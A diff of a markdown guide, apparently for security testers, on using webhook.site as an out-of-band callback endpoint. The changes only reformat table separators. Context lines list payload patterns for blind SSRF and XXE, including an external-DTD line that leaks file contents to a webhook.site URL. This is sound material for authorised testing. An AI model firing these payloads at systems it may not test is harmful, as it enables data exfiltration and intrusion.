@@ -28,7 +28,7 @@ Use it as the public callback endpoint for any blind vulnerability class, OAuth/
 ## When to Pick webhook.site
 
 | Need | Pick |
-| ---|---|
+| --- | --- |
 | HTTPS endpoint + DNS subdomain, full request UI, < 30 s setup | **webhook.site** |
 | Multi-protocol OAST (HTTP, DNS, SMTP, LDAP), self-hosted | `interactsh` (oast.pro / self-host) |
 | XSS-only blind callback with screenshot + DOM | XSS Hunter (xsshunter.com / self-host) |
@@ -112,7 +112,7 @@ Body size limit: 10 MB per request (free); contact provider for paid tier limits
 The point of webhook.site is to confirm "did the target side-effect actually fire". Pick the channel that the vulnerability class can reach.
 
 | Vulnerability | Channel | Payload pattern |
-| ---|---|---|
+| --- | --- | --- |
 | Blind SSRF | HTTP | `http://<UUID>.webhook.site/ssrf-probe?id=<MARKER>` or `https://webhook.site/<UUID>?via=ssrf` |
 | Blind XXE (HTTP egress) | HTTP via external DTD | DTD on attacker server referencing `http://webhook.site/<UUID>/?leak=&file;` |
 | Blind XXE (DNS only) | DNSHook | DTD that triggers DNS resolution of `<MARKER>.<id>.dnshook.site` |
@@ -154,7 +154,7 @@ Combine actions to build small dataflow pipelines (e.g. "if `X-Phish-Token` head
 ## Troubleshooting
 
 | Symptom | Likely cause | Fix |
-|---|---|---|
+| --- | --- | --- |
 | Callback never appears in UI | Token URL typo, target egress blocked, payload mis-encoded. | Curl the URL from your own box; check `*.dnshook.site` for DNS-only egress. |
 | Request body truncated / empty | 10 MB cap exceeded, or chunked encoding the proxy stripped. | Drop large fields, or use `whcli forward` to a local sink without the cap. |
 | Token returns 429 / "rate limit" | Free anonymous token hit the 100-request cap. | Upgrade to a paid token, or rotate tokens per probe. |
